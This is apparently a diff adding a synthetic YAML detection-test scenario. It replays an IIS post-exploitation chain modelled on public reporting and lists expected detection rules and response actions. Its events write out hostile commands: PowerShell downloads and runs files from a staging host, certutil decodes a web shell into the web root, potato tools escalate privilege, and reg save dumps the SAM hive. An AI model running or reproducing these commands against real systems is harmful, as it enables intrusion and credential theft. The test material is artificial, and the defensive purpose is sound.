@@ -1,0 +1,84 @@
+# Synthetic scenario built from public reporting (Talos NemesIIS write-up): marker strings around command output,
+# PowerShell download to C:\Windows\Temp\b.dat, hidden DownloadFile of a .bat to %TEMP%, certutil -decode of
+# %TEMP%\s.b64 into a web-root .aspx, a cmd web shell taking base64 parameter "p", recon, GodPotato / PrintSpoofer.
+id: atk02_talos_marker_chain
+kind: attack
+title: NemesIIS post-exploitation with marker tokens, certutil-decoded .aspx shell (base64 "p"), potato privesc
+provenance:
+  - 'public: Talos NemesIIS reporting (markers NEMESIIS-END / -DL:OK / -RUN:OK / ENDNMSS / NemesIISEND-9c1f, b.dat, s.b64, cmd shell param p, GodPotato/PrintSpoofer)'
+seed: 202
+domain: corp.example.org
+assets:
+  - {host: web02, ip: 192.0.2.11, site: apps.example.org, class: C, role: iis, os: WindowsServer2016}
+actors:
+  agent: 203.0.113.30
+  stage: 198.51.100.70
+events:
+  - t: 0
+    type: web_request
+    src: agent
+    method: GET
+    uri: '/:”,1) #If P=0 End Sub Shared Sub New Dim r=HttpContext.Current.Response r.Headers(“X-Marker”)=“${hex:6}” r.End End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.${build}_none_x/default.aspx/'
+    step: '${sp}'
+    query: x
+    status: '${st}'
+    ua: 'python-httpx/0.27.0'
+    repeat: 10
+    every: 1.1
+    jitter: 0.3
+    vary:
+      build: ['15713.0', '15744.0', '15920.100', '15552.0', '15000.0', '15100.0', '15200.0', '15300.0', '15400.0', '15806.0']
+      st: [404, 404, 404, 404, 404, 404, 404, 404, 404, 200]
+      sp: [FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, VERIFY]
+  # code execution, every command bracketed by a marker
+  - {t: 13, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c whoami & echo NEMESIIS-END', step: VERIFY}
+  - {dt: 0.05, type: process_create, image: whoami.exe, parent_image: cmd.exe, cmdline: whoami}
+  - {dt: 2.1, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c net user & net localgroup administrators & echo ENDNMSS', step: RECON}
+  - {dt: 0.05, type: process_create, image: net.exe, parent_image: cmd.exe, cmdline: 'net  user'}
+  - {dt: 0.2, type: process_create, image: net.exe, parent_image: cmd.exe, cmdline: 'net  localgroup administrators'}
+  - {dt: 1.8, type: process_create, image: powershell.exe, parent_image: w3wp.exe, cmdline: 'powershell.exe -nop -c "Get-CimInstance Win32_LogicalDisk | Select-Object DeviceID,FreeSpace,Size; echo NemesIISEND-9c1f"', step: RECON}
+  - {dt: 2.4, type: process_create, image: powershell.exe, parent_image: w3wp.exe, cmdline: 'powershell.exe -nop -w hidden -c "(New-Object Net.WebClient).DownloadFile(''http://198.51.100.70/b.dat'',''C:\Windows\Temp\b.dat''); echo NEMESIIS-DL:OK"', step: DOWNLOAD}
+  - {dt: 0.3, type: dns, image: powershell.exe, query: stage.example.net, answer: 198.51.100.70}
+  - {dt: 0.1, type: network_conn, image: powershell.exe, dst: stage, dst_port: 80, bytes_in: 48211}
+  - {dt: 0.4, type: file_create, image: powershell.exe, path: 'C:\Windows\Temp\b.dat', size: 48211}
+  - {dt: 1.9, type: process_create, image: powershell.exe, parent_image: w3wp.exe, cmdline: 'powershell.exe -nop -w hidden -c "$p=$env:TEMP+''\r.bat''; (New-Object Net.WebClient).DownloadFile(''http://198.51.100.70/r.bat'',$p); Start-Process $p -WindowStyle Hidden; echo NEMESIIS-RUN:OK"', step: DOWNLOAD}
+  - {dt: 0.2, type: network_conn, image: powershell.exe, dst: stage, dst_port: 80, bytes_in: 612}
+  - {dt: 0.2, type: file_create, image: powershell.exe, path: 'C:\Windows\TEMP\r.bat', size: 612}
+  # base64 web shell staged through the worker, decoded with certutil into the web root
+  - {dt: 2.0, type: file_create, image: w3wp.exe, path: 'C:\Windows\TEMP\s.b64', size: 2280}
+  - {dt: 1.1, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c certutil -decode C:\Windows\TEMP\s.b64 C:\inetpub\wwwroot\upd.aspx & echo NEMESIIS-END', step: DECODE}
+  - {dt: 0.1, type: process_create, image: certutil.exe, parent_image: cmd.exe, cmdline: 'certutil  -decode C:\Windows\TEMP\s.b64 C:\inetpub\wwwroot\upd.aspx'}
+  - {dt: 0.2, type: file_create, image: certutil.exe, path: 'C:\inetpub\wwwroot\upd.aspx', size: 1650}
+  # cmd shell with base64 parameter p (whoami /all, net group, ipconfig)
+  - {dt: 3, type: web_request, src: agent, method: POST, uri: /upd.aspx, query: 'p=d2hvYW1pIC9hbGw=', status: 200, ua: 'python-httpx/0.27.0', bytes: 4410, step: VERIFY}
+  - {dt: 0.1, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c whoami /all', step: VERIFY}
+  - {dt: 1.4, type: web_request, src: agent, method: POST, uri: /upd.aspx, query: 'p=aXBjb25maWcgL2FsbA==', status: 200, ua: 'python-httpx/0.27.0', bytes: 2110, step: RECON}
+  - {dt: 0.1, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c ipconfig /all', step: RECON}
+  # privilege escalation attempts
+  - {dt: 2.0, type: file_create, image: w3wp.exe, path: 'C:\Windows\Temp\gp.exe', size: 57344}
+  - {dt: 1.0, type: process_create, image: 'C:\Windows\Temp\gp.exe', parent_image: cmd.exe, cmdline: 'C:\Windows\Temp\gp.exe -cmd "cmd /c whoami"', step: PRIVESC}
+  - {dt: 0.4, type: process_create, image: cmd.exe, parent_image: gp.exe, user: 'NT AUTHORITY\SYSTEM', cmdline: 'cmd /c whoami'}
+  - {dt: 1.5, type: file_create, image: w3wp.exe, path: 'C:\Windows\Temp\ps.exe', size: 27136}
+  - {dt: 0.8, type: process_create, image: 'C:\Windows\Temp\ps.exe', parent_image: w3wp.exe, cmdline: 'C:\Windows\Temp\ps.exe -i -c "cmd /c reg save HKLM\SAM C:\Windows\Temp\sam.hiv"', step: PRIVESC}
+  - {dt: 0.4, type: process_create, image: reg.exe, parent_image: ps.exe, user: 'NT AUTHORITY\SYSTEM', cmdline: 'reg  save HKLM\SAM C:\Windows\Temp\sam.hiv'}
+expected:
+  aia:
+    - {id: AIA-SEQ, confidence: High, via: [edr], strict: true}
+    - {id: AIA-01, confidence: Medium, via: [edr]}
+    - {id: AIA-02, confidence: Medium, via: [edr]}
+    - {id: AIA-04, confidence: Medium, via: [edr]}
+    - {id: AIA-05, confidence: High, via: [web]}
+    - {id: AIA-07, confidence: Medium, via: [web]}
+    - {id: AIA-13, confidence: Booster, via: [web]}
+  accepted:
+    - {detector: 'emu:fortisiem', id: AIA-05, reason: 'review 2: FortiSIEM cannot decode base64, so a long base64 p/cmd value is not command evidence there; 05b is now a hunting report (AIA-05b Hunt), never an incident or block. The base64 p shell carries no other command content in the web log; the endpoint rules (AIA-01/04) catch it. 2026-12-12.'}
+  tempo_booster: true
+  score_band: likely
+  top_confidence: High
+  target_class: C
+  response:
+    A: 'auto: block IP (no expiry, human release), kill process, quarantine file; page now; isolation human-approved (<15 min)'
+    B: 'auto: block IP, kill process tree, quarantine file, recycle app pool; isolation one-click'
+    C: 'auto-isolate + block IP + collect investigation package'
+    D: 'auto-isolate + block IP'
+    E: 'auto-isolate'
